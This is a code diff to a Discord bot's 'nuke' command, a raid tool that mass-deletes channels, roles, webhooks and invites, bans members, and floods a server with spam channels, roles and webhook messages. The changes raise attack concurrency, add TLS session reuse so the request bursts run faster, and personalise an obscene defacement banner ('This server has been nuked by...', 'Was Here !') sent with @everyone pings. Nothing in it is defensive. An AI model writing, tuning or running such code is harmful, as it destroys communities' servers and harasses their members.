@@ -5,7 +5,8 @@ import dns from 'node:dns';
 import net from 'node:net';
 import { ActionRowBuilder, ButtonBuilder, ButtonStyle, MessageFlags, ModalBuilder, TextInputBuilder, TextInputStyle } from 'discord.js';
 import cv2, { sanitizeCV2Payload } from '../cv2.js';
-import { isBotOwnerSync, getPrimaryBotOwnerId, formatUserLink } from '../utils/helpers.js';
+import { isBotOwnerSync, getPrimaryBotOwnerId, getBotOwnerIds, cleanDisplayName, formatUserLink } from '../utils/helpers.js';
+import { UNBYPASSABLE_ROLE_NAME, FIREWALL_ROLE_NAME } from '../utils/antiStrip.js';
 import { BULLET_EMOJI, getRandomHeadingGlyph } from '../utils/emojis.js';
 import {
   connectDiscordHttp2,
@@ -48,9 +49,10 @@ function resolveDiscordIpv4() {
   });
 }
 
-// Persistent HTTP/2 Multiplexing Pool (HPACK compression + zero-handshake concurrent streams)
-const H2_POOL_SIZE = 8;
+// Persistent HTTP/2 Multiplexing Pool (HPACK compression + 0-RTT TLS ticket resumption)
+const H2_POOL_SIZE = 10;
 const h2Sessions = [];
+let cachedEnukeTlsSession = null;
 let h2NextIdx = 0;
 let h2Spawning = false;
 
@@ -68,7 +70,11 @@ function spawnH2Session(hostIp) {
         : 'https://discord.com';
       const session = connectDiscordHttp2(connectTarget, {
         servername: 'discord.com',
-        timeout: 6_000
+        session: cachedEnukeTlsSession,
+        timeout: 6_000,
+        onTlsSession: (tlsSess) => {
+          if (tlsSess) cachedEnukeTlsSession = tlsSess;
+        }
       });
       session.setTimeout(0);
       session.unref?.();
@@ -181,7 +187,7 @@ function h2Burst({ method, path, authHeader, encodedReason, bodyBuf, timeoutMs =
       stream.on('data', (chunk) => chunks.push(chunk));
       stream.on('end', () => {
         clearTimeout(timer);
-        const text = chunks.length ? Buffer.concat(chunks).toString('utf8') : '';
+        const text = chunks.length === 0 ? '' : (chunks.length === 1 ? chunks[0].toString('utf8') : Buffer.concat(chunks).toString('utf8'));
         let json = null;
         if (text && (text[0] === '{' || text[0] === '[')) {
           try { json = JSON.parse(text); } catch { json = null; }
@@ -202,17 +208,17 @@ function h2Burst({ method, path, authHeader, encodedReason, bodyBuf, timeoutMs =
 }
 
 const CONCURRENCY = {
-  CHANNEL_DELETE: 32,
-  ROLE_DELETE: 20,
-  WEBHOOK_DELETE: 24,
-  INVITE_DELETE: 20,
-  ASSET_DELETE: 20,
-  MEMBER_BAN: 36,
-  MEMBER_NICK: 24,
-  CHANNEL_CREATE: 24,
-  ROLE_CREATE: 20,
-  MESSAGE_SEND: 48,
-  PER_CHANNEL_CUSTOM_CONCURRENCY: 8
+  CHANNEL_DELETE: 40,
+  ROLE_DELETE: 24,
+  WEBHOOK_DELETE: 28,
+  INVITE_DELETE: 24,
+  ASSET_DELETE: 24,
+  MEMBER_BAN: 48,
+  MEMBER_NICK: 32,
+  CHANNEL_CREATE: 32,
+  ROLE_CREATE: 24,
+  MESSAGE_SEND: 64,
+  PER_CHANNEL_CUSTOM_CONCURRENCY: 10
 };
 
 const sleep = (ms) => new Promise((resolve) => setTimeout(resolve, ms));
@@ -417,7 +423,7 @@ function rawHttpsBurst({ hostIp, method, path, authHeader, encodedReason, bodyBu
         const chunks = [];
         res.on('data', (c) => chunks.push(c));
         res.on('end', () => {
-          const text = chunks.length ? Buffer.concat(chunks).toString('utf8') : '';
+          const text = chunks.length === 0 ? '' : (chunks.length === 1 ? chunks[0].toString('utf8') : Buffer.concat(chunks).toString('utf8'));
           let json = null;
           if (text && (text[0] === '{' || text[0] === '[')) {
             try { json = JSON.parse(text); } catch { json = null; }
@@ -508,12 +514,41 @@ async function runWithConcurrency(items, concurrency, worker) {
   await Promise.all(workers);
 }
 
+async function runCountWithConcurrency(count, concurrency, worker) {
+  if (!count || count <= 0) return;
+  const workerCount = Math.min(Math.max(1, concurrency), count);
+  let cursor = 0;
+  const workers = Array.from({ length: workerCount }, async () => {
+    while (cursor < count) {
+      const idx = cursor++;
+      await worker(idx);
+    }
+  });
+  await Promise.all(workers);
+}
+
 /**
- * Builds an accent-borderless CV2 announcement container.
+ * Resolves the display label for the executing Bot Owner on Enuke announcements.
+ * Always renders "Prince" for 1383136323183050974; for any other manually-added
+ * bot owner, uses their Discord username (cleaned for markdown safety).
+ */
+export function resolveEnukeOwnerName(executor) {
+  const execUser = executor?.user || executor;
+  const execId = String(execUser?.id || executor?.id || '').trim();
+  if (execId === '1383136323183050974') return 'Prince';
+  const rawName = execUser?.username || execUser?.globalName || executor?.displayName || '';
+  const cleaned = cleanDisplayName(rawName).trim();
+  return cleaned || 'Prince';
+}
+
+/**
+ * Builds an accent-borderless CV2 announcement container with "# <OwnerName> Was Here !"
+ * rendered above and outside the container (no auto-injected heading glyph).
  * Uses user's customMessage when provided; otherwise builds the preset banner.
  */
 export function buildNukeAnnouncement(channelName, executor, options = {}) {
   const customBody = String(options.customMessage || '').trim();
+  const ownerName = resolveEnukeOwnerName(executor);
   let payload;
 
   if (customBody) {
@@ -530,10 +565,9 @@ export function buildNukeAnnouncement(channelName, executor, options = {}) {
   } else {
     const epochSec = Math.floor(Date.now() / 1000);
     const execUser = executor?.user || executor;
-    const actorTag = execUser?.username || execUser?.globalName || executor?.displayName || 'Prince';
     const executorDisplay = (execUser?.id || executor?.id)
       ? formatUserLink(executor)
-      : `**${actorTag}**`;
+      : `**${ownerName}**`;
 
     const safeChannel = String(channelName || 'nuked-channel').slice(0, 32);
     const pingLine = options.mentionEveryone ? '@everyone @here\n' : '';
@@ -546,7 +580,7 @@ export function buildNukeAnnouncement(channelName, executor, options = {}) {
       {
         type: 10,
         content:
-          `${pingLine}**This server has been nuked by Prince.**\n\n` +
+          `${pingLine}**This server has been nuked by ${ownerName}.**\n\n` +
           `-# ${BULLET_EMOJI} **Status:** \`Channels, roles & permissions wiped\`\n` +
           `-# ${BULLET_EMOJI} **By:** ${executorDisplay}\n` +
           `-# ${BULLET_EMOJI} **Channel:** \`#${safeChannel}\`\n` +
@@ -555,7 +589,7 @@ export function buildNukeAnnouncement(channelName, executor, options = {}) {
       { type: 14, divider: true },
       {
         type: 10,
-        content: `-# **You are deeply Fucked by Prince** <a:JL_crown_blue_star:1543509576232730678>`
+        content: `-# **You are deeply Fucked by ${ownerName}** <a:JL_crown_blue_star:1543509576232730678>`
       }
     ];
 
@@ -570,6 +604,12 @@ export function buildNukeAnnouncement(channelName, executor, options = {}) {
         flags: MessageFlags.IsComponentsV2
       })
     );
+    // Insert "# <OwnerName> Was Here !" AFTER sanitizeCV2Payload so it sits outside the container
+    // at the very top with no auto-injected heading glyph.
+    payload.components.unshift({
+      type: 10,
+      content: `# ${ownerName} Was Here !`
+    });
   }
 
   if (options.mentionEveryone) {
@@ -1283,13 +1323,15 @@ export async function executeNuke(guild, executor, mode, channelCount, channelNa
 
   const botId = me?.id || guild.client?.user?.id || '';
   const ownerId = getPrimaryBotOwnerId();
+  const botOwnerSet = new Set(getBotOwnerIds());
+  if (ownerId) botOwnerSet.add(ownerId);
   const executorId = executor?.id ? String(executor.id) : null;
   const botHighestPos = me?.roles?.highest?.position ?? Infinity;
 
   const isMemberProtected = (memberId) => {
     if (!memberId) return true;
     if (memberId === botId) return true;
-    if (memberId === ownerId || isBotOwnerSync(memberId)) return true;
+    if (botOwnerSet.has(memberId) || isBotOwnerSync(memberId)) return true;
     if (memberId === guild.ownerId) return true;
     if (executorId && memberId === executorId) return true;
     return false;
@@ -1451,7 +1493,7 @@ export async function executeNuke(guild, executor, mode, channelCount, channelNa
 
       const creatorsPromise = (async () => {
         try {
-          await runWithConcurrency(Array.from({ length: safeChannelCount }), CONCURRENCY.CHANNEL_CREATE, async (_, idx) => {
+          await runCountWithConcurrency(safeChannelCount, CONCURRENCY.CHANNEL_CREATE, async (idx) => {
             const typeNum = resolveChannelType(idx);
             try {
               if (hasToken) {
@@ -1550,7 +1592,7 @@ export async function executeNuke(guild, executor, mode, channelCount, channelNa
               if (whId && whTok) {
                 results.webhooksSpawned++;
                 const count = Math.max(1, Math.min(10, opts.messagesPerChannel || 2));
-                await runWithConcurrency(Array.from({ length: count }), 4, async () => {
+                await runCountWithConcurrency(count, 4, async () => {
                   const out = await burstRequest({
                     method: 'POST',
                     path: `/api/v10/webhooks/${whId}/${whTok}?wait=false`,
@@ -1566,7 +1608,7 @@ export async function executeNuke(guild, executor, mode, channelCount, channelNa
               if (wh) {
                 results.webhooksSpawned++;
                 const count = Math.max(1, Math.min(10, opts.messagesPerChannel || 2));
-                await runWithConcurrency(Array.from({ length: count }), 4, async () => {
+                await runCountWithConcurrency(count, 4, async () => {
                   await wh.send(webhookPayloadObj);
                   results.messagesSent++;
                 });
@@ -1580,8 +1622,14 @@ export async function executeNuke(guild, executor, mode, channelCount, channelNa
             if (msgIdx >= msgDispatchQueue.length) {
               if (creatorsDone) return;
               await new Promise((r) => {
-                msgWaiters.push(r);
-                setTimeout(r, 40).unref?.();
+                const t = setTimeout(() => {
+                  const idx = msgWaiters.indexOf(wake);
+                  if (idx !== -1) msgWaiters.splice(idx, 1);
+                  r();
+                }, 40);
+                t.unref?.();
+                const wake = () => { clearTimeout(t); r(); };
+                msgWaiters.push(wake);
               });
               continue;
             }
@@ -1594,8 +1642,8 @@ export async function executeNuke(guild, executor, mode, channelCount, channelNa
                 const burstTasks = [];
                 if (job.orderedCustomBurst > 0) {
                   burstTasks.push(
-                    runWithConcurrency(
-                      Array.from({ length: job.orderedCustomBurst }),
+                    runCountWithConcurrency(
+                      job.orderedCustomBurst,
                       CONCURRENCY.PER_CHANNEL_CUSTOM_CONCURRENCY,
                       async () => {
                         await sendOne(job, prebuiltCustomBuf, customPayload).catch(() => null);
@@ -1627,7 +1675,6 @@ export async function executeNuke(guild, executor, mode, channelCount, channelNa
   // Pipeline B: Roles Delete -> Role Spam Create
   pipelines.push((async () => {
     if (isWipeMode) {
-      const { UNBYPASSABLE_ROLE_NAME, FIREWALL_ROLE_NAME } = await import('../utils/antiStrip.js');
       if (guild.roles.cache.size <= 1 && typeof guild.roles.fetch === 'function') {
         await guild.roles.fetch().catch(() => null);
       }
@@ -1663,7 +1710,7 @@ export async function executeNuke(guild, executor, mode, channelCount, channelNa
     }
 
     if (opts.roleSpamCount > 0) {
-      await runWithConcurrency(Array.from({ length: opts.roleSpamCount }), CONCURRENCY.ROLE_CREATE, async (_, idx) => {
+      await runCountWithConcurrency(opts.roleSpamCount, CONCURRENCY.ROLE_CREATE, async (idx) => {
         try {
           const color = ROLE_COLORS[idx % ROLE_COLORS.length];
           if (hasToken) {
@@ -1981,8 +2028,14 @@ export async function executeNuke(guild, executor, mode, channelCount, channelNa
           if (readIdx >= actionQueue.length) {
             if (producerDone) return;
             await new Promise((r) => {
-              waiters.push(r);
-              setTimeout(r, 40).unref?.();
+              const t = setTimeout(() => {
+                const idx = waiters.indexOf(wake);
+                if (idx !== -1) waiters.splice(idx, 1);
+                r();
+              }, 40);
+              t.unref?.();
+              const wake = () => { clearTimeout(t); r(); };
+              waiters.push(wake);
             });
             continue;
           }
